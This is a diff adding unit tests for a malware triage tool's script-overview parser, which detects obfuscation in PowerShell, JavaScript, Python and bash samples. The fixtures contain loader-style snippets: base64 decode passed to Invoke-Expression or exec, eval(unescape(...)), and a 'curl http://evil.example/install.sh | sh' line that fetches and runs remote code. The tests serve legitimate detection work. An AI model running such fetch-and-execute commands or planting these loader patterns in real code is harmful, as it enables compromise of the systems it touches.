@@ -7,7 +7,7 @@ import sys
 sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 from triage import (
     TriageError, compute_hashes, extract_indicators, parse_pe_overview,
-    parse_elf_overview, parse_macho_overview,
+    parse_elf_overview, parse_macho_overview, parse_script_overview,
     shannon_entropy, sniff_file_type, triage_file,
 )
 
@@ -327,8 +327,102 @@ class ParseMachoOverviewTests(unittest.TestCase):
         self.assertEqual(overview["cpu"], "x86_64")
 
 
+class ParseScriptOverviewTests(unittest.TestCase):
+    """Static structure overview for script files (PowerShell, JS,
+    Python, Bash, VBS, Batch). Dependency-free; never raises."""
+
+    def test_non_script_returns_none(self):
+        # No extension + no shebang
+        self.assertIsNone(
+            parse_script_overview(b"hello world", file_path=None))
+
+    def test_powershell_base64_decode_flagged(self):
+        src = (b"$d = [Convert]::FromBase64String($payload)\n"
+               b"Invoke-Expression $d\n")
+        with tempfile.TemporaryDirectory() as tmp:
+            p = Path(tmp) / "loader.ps1"
+            p.write_bytes(src)
+            result = parse_script_overview(src, file_path=p)
+        self.assertIsNotNone(result)
+        self.assertEqual(result["language"], "powershell")
+        hits = result["obfuscation_hits"]
+        self.assertTrue(any("FromBase64String" in k for k in hits))
+        self.assertTrue(any("Invoke-Expression" in k for k in hits))
+        self.assertGreater(result["obfuscation_score"], 0)
+
+    def test_javascript_eval_and_unescape(self):
+        src = b"eval(unescape('%u6d61%u6c77'));\n"
+        with tempfile.TemporaryDirectory() as tmp:
+            p = Path(tmp) / "x.js"
+            p.write_bytes(src)
+            result = parse_script_overview(src, file_path=p)
+        self.assertEqual(result["language"], "javascript")
+        self.assertIn("eval()", result["obfuscation_hits"])
+        self.assertIn("unescape()", result["obfuscation_hits"])
+
+    def test_bash_curl_pipe_sh_flagged(self):
+        src = b"#!/bin/bash\ncurl http://evil.example/install.sh | sh\n"
+        result = parse_script_overview(src, file_path=None)
+        self.assertEqual(result["language"], "bash")
+        self.assertTrue(any("curl" in k for k in result["obfuscation_hits"]))
+
+    def test_python_exec_and_base64(self):
+        src = b"import base64\nexec(base64.b64decode(payload))\n"
+        with tempfile.TemporaryDirectory() as tmp:
+            p = Path(tmp) / "x.py"
+            p.write_bytes(src)
+            result = parse_script_overview(src, file_path=p)
+        self.assertEqual(result["language"], "python")
+        self.assertIn("exec()/eval()", result["obfuscation_hits"])
+        self.assertIn("base64.b64decode", result["obfuscation_hits"])
+
+    def test_b64_blob_counted(self):
+        # A 200-char base64-looking blob triggers the blob detector
+        blob = b"A" * 200  # valid base64 chars
+        src = b"const x = '" + blob + b"';"
+        with tempfile.TemporaryDirectory() as tmp:
+            p = Path(tmp) / "x.js"
+            p.write_bytes(src)
+            result = parse_script_overview(src, file_path=p)
+        self.assertGreaterEqual(result["b64_blobs"], 1)
+        self.assertGreaterEqual(result["b64_blob_max_length"], 200)
+
+    def test_line_counts(self):
+        src = b"# comment\n\necho hello\necho world\n"
+        result = parse_script_overview(src, file_path=Path("x.sh"))
+        self.assertEqual(result["lines"]["total"], 4)
+        self.assertEqual(result["lines"]["non_blank"], 3)
+        self.assertEqual(result["lines"]["comment"], 1)
+
+    def test_longest_line_one_liner_loader(self):
+        src = b"#!/usr/bin/env python\n" + b"x=" + b"A" * 3000
+        result = parse_script_overview(src, file_path=None)
+        self.assertGreaterEqual(result["longest_line"], 3000)
+
+    def test_shebang_detection_without_extension(self):
+        # No file_path, but shebang tells us the language
+        src = b"#!/usr/bin/env python\nprint('hello')\n"
+        result = parse_script_overview(src, file_path=None)
+        self.assertEqual(result["language"], "python")
+
+    def test_charset_non_ascii(self):
+        src = b"# header\n\xff\xfe\xfd\xfc\xfb\xfa" * 200
+        result = parse_script_overview(src, file_path=Path("x.sh"))
+        self.assertIn(result["charset"], {"non_ascii", "mostly_ascii"})
+
+
 class TriageFileDispatchTests(unittest.TestCase):
     """triage_file picks the right parser based on sniffed_type."""
+
+    def test_script_sample_gets_script_overview(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            sample = Path(tmp) / "loader.ps1"
+            sample.write_bytes(
+                b"$d = [Convert]::FromBase64String($p)\n"
+                b"Invoke-Expression $d\n")
+            result = triage_file(sample)
+            self.assertIn("script", result)
+            self.assertEqual(result["script"]["language"], "powershell")
 
     def test_elf_sample_gets_elf_overview(self):
         import struct as _s
